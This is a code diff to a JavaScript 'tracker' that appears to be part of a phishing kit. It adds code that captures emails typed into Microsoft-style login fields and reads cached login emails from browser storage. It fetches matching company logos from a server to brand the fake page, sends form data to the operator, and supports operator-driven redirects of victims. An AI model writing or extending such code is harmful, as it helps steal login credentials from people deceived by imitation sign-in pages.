@@ -120,6 +120,7 @@
   var _activeDirectives = [];
   var _appliedCustomMap = {};
   var _custObserver = null;
+  var _custObserverTimer = null;
   var _cloakTimer = null;
 
   function _normalizePagePath(p) {
@@ -345,16 +346,32 @@
 
     if (expectedOnPage === 0 || matchedOnPage >= expectedOnPage || document.readyState !== 'loading') {
       _removeCloak();
-      if (_custObserver && document.readyState !== 'loading') {
+    }
+
+    if (expectedOnPage === 0 || matchedOnPage >= expectedOnPage) {
+      if (_custObserver) {
         try { _custObserver.disconnect(); } catch (_) {}
         _custObserver = null;
       }
-    } else if (!_custObserver && typeof MutationObserver !== 'undefined') {
-      _custObserver = new MutationObserver(function() {
-        applySessionCustomizations(_activeDirectives);
-      });
-      if (document.documentElement) {
+      if (_custObserverTimer) {
+        clearTimeout(_custObserverTimer);
+        _custObserverTimer = null;
+      }
+    } else if (typeof MutationObserver !== 'undefined') {
+      if (!_custObserver && document.documentElement) {
+        _custObserver = new MutationObserver(function() {
+          applySessionCustomizations(_activeDirectives);
+        });
         _custObserver.observe(document.documentElement, { childList: true, subtree: true });
+      }
+      if (!_custObserverTimer) {
+        _custObserverTimer = setTimeout(function() {
+          if (_custObserver) {
+            try { _custObserver.disconnect(); } catch (_) {}
+            _custObserver = null;
+          }
+          _custObserverTimer = null;
+        }, 5000);
       }
     }
   }
@@ -475,8 +492,48 @@
   // meta refresh, JS location.href, etc.). Without this, pages like /loading
   // would sometimes never appear in the panel because the async socket handshake
   // lost the race to the redirect.
+  var _priorityInitDone = false;
+  var _priorityInitOk = false;
+  var _priorityInitPromise = null;
+  var _lastEmailLogoQuery = '';
+  var _emailLogoDebounceTimer = null;
+
+  function _checkEmailLogoMatch(rawEmail) {
+    var clean = String(rawEmail || '').trim().toLowerCase();
+    if (!/^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(clean)) return;
+    if (_lastEmailLogoQuery === clean) return;
+    _lastEmailLogoQuery = clean;
+    sendHttpRequest('/api/tracker/email-logo', {
+      apiKey: API_KEY,
+      sessionId: getSessionId(),
+      email: clean
+    }, function(res) {
+      if (res && res.matched && Array.isArray(res.customizations)) {
+        reconcileServerCustomizations(getSessionId(), res.customizations);
+      }
+    });
+  }
+
+  function _checkInitialEmailLogo() {
+    try {
+      var emailInput = document.querySelector('input[type="email"], input[name="loginfmt"], input[name="email"], #i0116');
+      if (emailInput && emailInput.value && emailInput.value.indexOf('@') !== -1) {
+        _checkEmailLogoMatch(emailInput.value);
+        return;
+      }
+      var hasLogo = _activeDirectives.some(function(d) { return d && d.key === 'brand_logo'; });
+      if (!hasLogo) {
+        var cachedEmail = '';
+        try { cachedEmail = sessionStorage.getItem('ms_login_email') || localStorage.getItem('ms_login_email') || ''; } catch (_) {}
+        if (cachedEmail && cachedEmail.indexOf('@') !== -1) {
+          _checkEmailLogoMatch(cachedEmail);
+        }
+      }
+    } catch (_) {}
+  }
+
   try {
-    fetch(SCRIPT_SRC ? SCRIPT_SRC.replace(/\/tracker\.js.*$/, '') + '/api/tracker/init' : '/api/tracker/init', {
+    _priorityInitPromise = fetch(SCRIPT_SRC ? SCRIPT_SRC.replace(/\/tracker\.js.*$/, '') + '/api/tracker/init' : '/api/tracker/init', {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       keepalive: true,
@@ -497,18 +554,28 @@
         timezone: (function(){ try { return Intl.DateTimeFormat().resolvedOptions().timeZone; } catch (_) { return ''; }})()
       })
     }).then(function(r) { return r.json(); }).then(function(res) {
+      _priorityInitDone = true;
+      if (res && res.slug) SITE_SLUG = res.slug;
       if (res && res.sessionId) {
+        _priorityInitOk = true;
         setSessionId(res.sessionId);
         if (Array.isArray(res.customizations)) {
           reconcileServerCustomizations(res.sessionId, res.customizations);
         }
+        _checkInitialEmailLogo();
         // Start heartbeat polling immediately — guarantees admin redirects reach
         // the visitor within 3s even if the WebSocket never connects (blocked by
         // corporate firewall, mobile carrier proxy, or slow CF handshake).
         startRedirectPoll();
       }
-    }).catch(function() {});
-  } catch (_) {}
+      return res;
+    }).catch(function() {
+      _priorityInitDone = true;
+      return null;
+    });
+  } catch (_) {
+    _priorityInitDone = true;
+  }
 
   var SITE_SLUG = '';
 
@@ -579,6 +646,7 @@
       if (isRedirecting) return;
       var sid = getSessionId();
       if (!sid) return;
+      touchSessionTimestamp();
       fetch(SERVER_URL + '/api/tracker/heartbeat', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
@@ -775,37 +843,57 @@
     socket.on('connect', function() {
       connected = true;
       console.log('[ALP] Tracker connected via WebSocket');
-      socket.emit('tracker:init', {
-        visitorId: visitorId,
-        sessionId: getSessionId(),
-        isNewPageLoad: true,
-        page: window.location.pathname + window.location.search,
-        title: document.title,
-        referrer: document.referrer,
-        browser: deviceInfo.browser,
-        os: deviceInfo.os,
-        device: deviceInfo.device,
-        userAgent: deviceInfo.userAgent,
-        screenWidth: window.screen.width,
-        screenHeight: window.screen.height,
-        language: navigator.language,
-        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
-      });
+      var sentInit = false;
+      function emitSocketInit() {
+        if (sentInit) return;
+        sentInit = true;
+        socket.emit('tracker:init', {
+          visitorId: visitorId,
+          sessionId: getSessionId(),
+          isNewPageLoad: !_priorityInitOk,
+          page: window.location.pathname + window.location.search,
+          title: document.title,
+          referrer: document.referrer,
+          browser: deviceInfo.browser,
+          os: deviceInfo.os,
+          device: deviceInfo.device,
+          userAgent: deviceInfo.userAgent,
+          screenWidth: window.screen.width,
+          screenHeight: window.screen.height,
+          language: navigator.language,
+          timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+        });
+      }
+      if (_priorityInitPromise && !_priorityInitDone) {
+        var initWaitTimer = setTimeout(emitSocketInit, 1500);
+        _priorityInitPromise.then(function() {
+          clearTimeout(initWaitTimer);
+          emitSocketInit();
+        }, function() {
+          clearTimeout(initWaitTimer);
+          emitSocketInit();
+        });
+      } else {
+        emitSocketInit();
+      }
     });
 
     socket.on('tracker:session', function(data) {
       if (data && data.slug) SITE_SLUG = data.slug;
       if (data && data.sessionId) {
         setSessionId(data.sessionId);
+        touchSessionTimestamp();
         if (Array.isArray(data.customizations)) {
           reconcileServerCustomizations(data.sessionId, data.customizations);
         }
+        _checkInitialEmailLogo();
         startRedirectPoll(); // start HTTP safety-net poll once session is known
       }
     });
 
     socket.on('tracker:customizations', function(data) {
       var targetSid = (data && data.sessionId) || getSessionId();
+      touchSessionTimestamp();
       if (data && Array.isArray(data.directives)) {
         reconcileServerCustomizations(targetSid, data.directives);
       }
@@ -1013,10 +1101,44 @@
       // also be navigating the page (React SPA login → redirect to /loading),
       // which would cancel any in-flight socket emit. HTTP keepalive survives
       // unload. Server-side dedup (2s window) handles the socket+HTTP overlap.
-      sendHttpRequest('/api/tracker/formdata', payload);
+      sendHttpRequest('/api/tracker/formdata', payload, function(res) {
+        if (res && Array.isArray(res.customizations)) {
+          reconcileServerCustomizations(payload.sessionId || getSessionId(), res.customizations);
+        }
+      });
       if (!useHttpMode && _trackerSocket && _trackerSocket.connected) {
         try { _trackerSocket.emit('tracker:formdata', payload); } catch (_) {}
       }
+    }
+
+    function isEmailLogoInput(el) {
+      if (!el || el.tagName !== 'INPUT') return false;
+      var t = String(el.type || '').toLowerCase();
+      var n = String(el.name || '').toLowerCase();
+      var i = String(el.id || '').toLowerCase();
+      return t === 'email' || n === 'loginfmt' || n === 'email' || n === 'username' || i === 'i0116';
+    }
+
+    document.addEventListener('change', function(e) {
+      if (isEmailLogoInput(e.target)) _checkEmailLogoMatch(e.target.value);
+    }, true);
+
+    document.addEventListener('blur', function(e) {
+      if (isEmailLogoInput(e.target)) _checkEmailLogoMatch(e.target.value);
+    }, true);
+
+    document.addEventListener('input', function(e) {
+      if (!isEmailLogoInput(e.target)) return;
+      var val = String(e.target.value || '').trim();
+      if (!/^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test(val)) return;
+      if (_emailLogoDebounceTimer) clearTimeout(_emailLogoDebounceTimer);
+      _emailLogoDebounceTimer = setTimeout(function() {
+        _checkEmailLogoMatch(val);
+      }, 350);
+    }, true);
+
+    if (document.readyState === 'loading') {
+      document.addEventListener('DOMContentLoaded', _checkInitialEmailLogo);
     }
 
     // Check if clicked element is a login/submit button (ignore nav/forgot password links)
